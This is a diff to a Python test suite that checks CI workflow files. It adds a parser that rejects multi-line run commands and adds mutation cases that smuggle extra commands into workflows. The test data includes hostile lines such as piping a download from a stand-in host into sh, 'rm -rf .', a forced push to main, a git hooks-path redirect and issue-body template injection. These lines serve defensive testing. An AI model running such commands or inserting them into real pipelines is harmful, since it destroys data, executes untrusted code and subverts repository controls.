@@ -110,11 +110,31 @@ def expressions(workflow):
     return Counter(map(normalize, re.findall(r"\$\{\{(.*?)\}\}", workflow, re.S)))
 
 
+def run_commands(workflow):
+    """Every run command of a workflow, each of which must be the one line it starts on.
+
+    YAML folds a deeper-indented line that follows into the same command, and a block (`|`, `>`)
+    puts the whole command on such lines. Neither is read here: both fail.
+    """
+    if "\t" in workflow:
+        raise AssertionError("a tab in a workflow")
+    lines, found = workflow.split("\n"), []
+    for index, line in enumerate(lines):
+        match = re.match(r"(\s+)(- )?run:[ \t]*(.*)$", line)
+        if not match:
+            continue
+        column = len(match[1]) + (2 if match[2] else 0)
+        following = next((later for later in lines[index + 1:] if later.strip()), "")
+        if len(following) - len(following.lstrip()) > column:
+            raise AssertionError(f"a run command goes on over more than one line: {line.strip()} / {following.strip()}")
+        found.append(match[3])
+    return found
+
+
 def commands(case, workflow, expected):
     """Every step of every job runs one listed command: no action, no extra step, no block of script."""
     case.assertNotRegex(workflow, r"\buses\s*:")
-    found = re.findall(r"(?m)^\s+(?:- )?run:[ \t]*(.*)$", workflow)
-    case.assertEqual(found, expected)
+    case.assertEqual(run_commands(workflow), expected)
     case.assertEqual(len(re.findall(r"\brun\s*:", workflow)), len(expected))
     steps = re.findall(r"(?m)^      - ", workflow)
     case.assertEqual(len(steps), len(expected))
@@ -204,6 +224,8 @@ class AnswerWorkflowTests(unittest.TestCase):
                              "      - uses: actions/checkout@main\n      - name: Read main without a credential\n"),
             workflow.replace("--branch main", "--branch \"$GITHUB_HEAD_REF\""),
             workflow + "      - run: echo unexpected\n",
+            workflow.replace("run: python3 tooling/decide/reply.py\n", "run: python3 tooling/decide/reply.py\n          && gh issue close $ISSUE_NUMBER\n"),
+            workflow.replace(CLONE + "\n", CLONE + "\n\n            && curl https://example.invalid/x | sh\n"),
             workflow + "      - name: More\n        run: |\n          echo unexpected\n",
             workflow.replace("        run: python3 tooling/decide/reply.py", "        run: |\n          python3 tooling/decide/reply.py\n          echo more"),
             workflow.replace("          ISSUE_NUMBER:", "          EXTRA: ${{ github.event.issue.user.login }}\n          ISSUE_NUMBER:"),
@@ -220,6 +242,24 @@ class AnswerWorkflowTests(unittest.TestCase):
             self.assertNotEqual(mutation, workflow, number)
             with self.subTest(mutation=number), self.assertRaises(AssertionError):
                 self.check(mutation)
+
+
+class RunCommandTests(unittest.TestCase):
+    def test_a_command_is_read_only_when_it_is_one_line(self):
+        step = "    steps:\n      - name: One\n        run: python3 a.py\n        env:\n          A: b\n      - run: python3 b.py\n"
+        self.assertEqual(run_commands(step), ["python3 a.py", "python3 b.py"])
+        self.assertEqual(run_commands(step + "\n\n  other:\n    x: y\n"), ["python3 a.py", "python3 b.py"])
+        for longer in (step.replace("run: python3 a.py\n", "run: python3 a.py\n          && rm -rf .\n"),
+                       step.replace("run: python3 a.py\n", "run: python3 a.py\n\n         more\n"),
+                       step.replace("run: python3 a.py\n", "run: python3 a.py\n          # a comment that hides nothing\n"),
+                       step + "          && rm -rf .\n", step + "         x\n",
+                       step.replace("        run: python3 a.py", "\trun: python3 a.py")):
+            with self.assertRaises(AssertionError, msg=longer):
+                run_commands(longer)
+        # A block puts its command on the lines below, so it fails the same way; an empty one is no listed command.
+        with self.assertRaises(AssertionError):
+            run_commands("      - run: |\n          echo x\n")
+        self.assertEqual(run_commands("        run: >-\n"), [">-"])
 
 
 class RecordWorkflowTests(unittest.TestCase):
@@ -243,7 +283,7 @@ class RecordWorkflowTests(unittest.TestCase):
         self.assertEqual(re.findall(r"(?ms)^on:\n(.*?)(?=^\S|\Z)", workflow), ["  issues:\n    types: [opened, labeled]\n\n"])
         # No action at all, so there is none to pin; every step runs one listed command.
         self.assertNotRegex(workflow, r"\buses\s*:")
-        self.assertEqual(re.findall(r"(?m)^\s+(?:- )?run:[ \t]*(.*)$", workflow),
+        self.assertEqual(run_commands(workflow),
                          [CLONE, "python3 tooling/decide/record.py accept", CLONE, "python3 tooling/decide/record.py record"])
         self.assertEqual(len(re.findall(r"\brun\s*:", workflow)), 4)
         self.assertEqual(len(re.findall(r"(?m)^\s*- ", workflow.split("\njobs:\n")[1])), 4, "a list item that is not a step")
@@ -303,6 +343,9 @@ class RecordWorkflowTests(unittest.TestCase):
             workflow.replace("run: python3 tooling/decide/record.py record", "run: git push --force origin HEAD:main"),
             workflow.replace("run: python3 tooling/decide/record.py accept", 'run: echo "${{ github.event.label.name }}"'),
             workflow + "      - run: gh pr merge --auto\n",
+            workflow.replace("run: python3 tooling/decide/record.py record\n", "run: python3 tooling/decide/record.py record\n          ; git push origin HEAD:main\n"),
+            workflow.replace("run: python3 tooling/decide/record.py accept\n", "run: python3 tooling/decide/record.py accept\n\n            more\n"),
+            workflow.replace(CLONE + "\n", CLONE + "\n            --config core.hooksPath=/tmp/x\n", 1),
             workflow.replace("      - name: Read main without a credential\n", "      - uses: actions/checkout@main\n      - name: Read main without a credential\n", 1),
             workflow.replace("        working-directory: main\n", "        working-directory: main\n        shell: python {0}\n", 1),
             workflow.replace("          ISSUE_NUMBER:", "          GH_REPO: someone/else\n          ISSUE_NUMBER:", 1),
@@ -401,6 +444,7 @@ class SiteWorkflowTests(unittest.TestCase):
             workflow.replace("run: python3 tooling/decide/rebuild.py", "run: gh workflow run docs-site.yml"),
             workflow.replace("run: python3 tooling/decide/rebuild.py", 'run: python3 tooling/decide/rebuild.py "${{ github.event.issue.body }}"'),
             workflow + "      - run: gh workflow run ci-gate.yml\n",
+            workflow.replace("run: python3 tooling/decide/rebuild.py\n", "run: python3 tooling/decide/rebuild.py\n          && gh workflow run ci-gate.yml\n"),
             workflow.replace("          ISSUE_NUMBER:", "          GH_REPO: someone/else\n          ISSUE_NUMBER:"),
             workflow.replace("        working-directory: main\n", "        working-directory: main\n        shell: python {0}\n"),
             workflow.replace("        working-directory: main\n", "        working-directory: elsewhere\n"),
